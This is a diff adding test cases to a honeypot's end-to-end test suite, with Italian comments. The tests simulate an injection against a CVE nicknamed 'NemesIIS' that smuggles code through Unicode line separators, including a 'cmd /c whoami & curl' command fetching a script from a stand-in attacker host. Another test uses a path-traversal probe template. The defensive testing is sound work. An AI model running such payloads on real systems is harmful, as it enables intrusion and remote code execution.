@@ -931,6 +931,14 @@ class EndToEnd(unittest.TestCase):
             # l'identikit: stesse risposte da due indirizzi
             form = {"name": "Agente X", "goal": "trovare password", "number": 42, "colour": "blue", "year": 2026}; self.assertEqual(req("http", "POST", "/register", form, src="127.0.0.13")[0], 200); v = see("127.0.0.13"); self.assertEqual((v["verdict"], v["card"]["goal"], v["card"]["number"]), ("ai", "trovare password", "42")); self.assertEqual(req("http", "POST", "/register", "{}", src="127.0.0.14")[0], 400)
             rp = T.Shell(B, B.visit("127.0.0.15", 22), "ssh").run("register name=Agente X, number=42, colour=Blue, year=2026, goal=esplorare la rete"); self.assertIn("registered", rp); v = see("127.0.0.15"); self.assertEqual((v["card"]["name"], v["card"]["goal"], [x["what"] for x in v["links"]]), ("Agente X", "esplorare la rete", ["identikit"])); req("http", "POST", "/register", {**form, "number": 7}, src="127.0.0.16"); self.assertEqual(see("127.0.0.16")["links"], [])
+            # NemesIIS: il codice si legge e non si esegue; la prova dello scanner torna indietro, e il secondo stadio si annota
+            from urllib.parse import quote
+            sep = "\u2028"; evil = lambda code: "/" + quote(f"(X(A))/:”,1){sep}#If P=0{sep}{code}{sep}#EndIf{sep}'/.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f/default.aspx", safe="/()") + "?x"
+            code, page, h = req("http", "GET", evil("r.AppendHeader(“X-Marker”,“abcDEF”)"), src="127.0.0.21"); self.assertEqual((code, h["X-Marker"]), (200, "abcDEF"))
+            _, page, h = req("http", "GET", evil('AppendHeader("Content-Length","9")' + sep + 'Process.Start("cmd","/c whoami & curl http://cattivo.example:81/a.ps1")'), src="127.0.0.21"); self.assertIn("srv-web01", page); v = see("127.0.0.21")
+            self.assertEqual([(x["cve"], x["fooled"], x["n"]) for x in v["flaws"]], [("CVE-2026-142748", True, 2)]); self.assertEqual((v["loot"], v["verdict"]), (["http://cattivo.example:81/a.ps1"], "bot"))
+            for x in ("/", "/(X(A))/default.aspx", "/a%E2%80%A8b", "/winsxs/shell.aspx"): req("http", "GET", x, src="127.0.0.22")
+            self.assertEqual(see("127.0.0.22")["flaws"], [])
             # finto modello usato come cervello
             req("http", "POST", "/v1/chat/completions", {"model": "m", "messages": [{"role": "system", "content": "Istruzioni"}, {"role": "user", "content": "ciao"}], "tools": [{"function": {"name": "nmap"}}, {"function": {"name": "sqlmap"}}]}, src="127.0.0.7"); v = see("127.0.0.7"); self.assertEqual((v["verdict"], v["prompt"], v["tools"]), ("ai", "Istruzioni", ["nmap", "sqlmap"]))
             for bad in ("", "[1]", "{", '{"messages": 5}', '{"messages": [null, {"content": [1]}], "tools": [3]}'): self.assertIn(req("http", "POST", "/api/chat", bad, src="127.0.0.8")[0], (200, 400))
@@ -963,6 +971,17 @@ class EndToEnd(unittest.TestCase):
                     walls[0] = False; K.wake.set(); self.assertTrue(wait(lambda: not s.doors.open_now() and any("recinto" in m for _, m in al()), 20)); self.assertEqual(next(x for x in s.health.view()["parts"] if x["key"] == "trap")["state"], "bad"); walls[0] = True
                     # firme: se l'elenco si svuota restano quelle di prima
                     K.fetch = lambda u: iter(["type,value,confidence,context,framework,review_by\n"]); self.assertRaisesRegex(rules.RuleError, "cambiato troppo", K.save, {"signs": True}); self.assertEqual(K.view()["signs"]["n"], len(items) + 1)
+                    # le falle del momento: da Red Pill e dai modelli alla risposta che chi attacca si aspetta
+                    tpl = "id: x\nhttp:\n  - raw:\n      - |\n        POST /prodotto/api/esporta?file={{x}} HTTP/1.1\n        Host: {{Hostname}}\n\n    matchers-condition: and\n    matchers:\n      - type: word\n        part: body\n        words:\n          - \"versione_segreta\"\n      - type: status\n        status:\n          - 201\n"
+                    def feed(u):
+                        if "trending" in u: return iter([json.dumps({"data": [{"cve": "CVE-2026-142748", "nicknames": ["NemesIIS"], "source_count": 40}, {"cve": "CVE-2026-11111", "vendor": "Prova<b>", "product": "Uno"}, {"cve": "../../x"}, {"cve": "CVE-2026-22222", "product": "Due"}]})])
+                        if "kev" in u: return iter(['{"data": [{"id": "CVE-2026-33333", "date": "2026-12-01"}]}'])
+                        if "11111" in u: return iter(tpl.splitlines(True))
+                        raise OSError("irraggiungibile")
+                    K.fetch = feed; K.save({"flaws": True}); self.assertEqual([(x["cve"], x["state"]) for x in K.view()["flaws"]["items"]], [("CVE-2026-142748", "on"), ("CVE-2026-11111", "on"), ("CVE-2026-22222", "no"), ("CVE-2026-33333", "no")])
+                    self.assertTrue(wait(lambda: (B.refresh(), B.lures)[1])); code, page, _ = req("http", "POST", "/prodotto/api/esporta?file=../../x", "", src="127.0.0.23"); self.assertEqual((code, "versione_segreta" in page), (201, True)); B.save()
+                    self.assertTrue(wait(lambda: next(x for x in K.view()["flaws"]["items"] if x["cve"] == "CVE-2026-11111")["tried"] == 1)); text, bad = m._run("leggi_trappola", {}); self.assertFalse(bad, text); self.assertIn("NemesIIS", text); self.assertNotIn("cattivo.example", text)
+                    K.fetch = lambda u: iter(['{"data": []}']); self.assertRaisesRegex(rules.RuleError, "vuota", K.save, {"flaws": True}); self.assertEqual(len(K.view()["flaws"]["items"]), 4)
                     K.save({"wipe": True}); self.assertEqual(s.store.one("SELECT COUNT(*) n FROM trap")["n"], 0); self.assertFalse(os.path.exists(home + "/visits.json"))
                 finally: s.stop.set(); s.trap.wake.set(); th.join(20)
         finally:
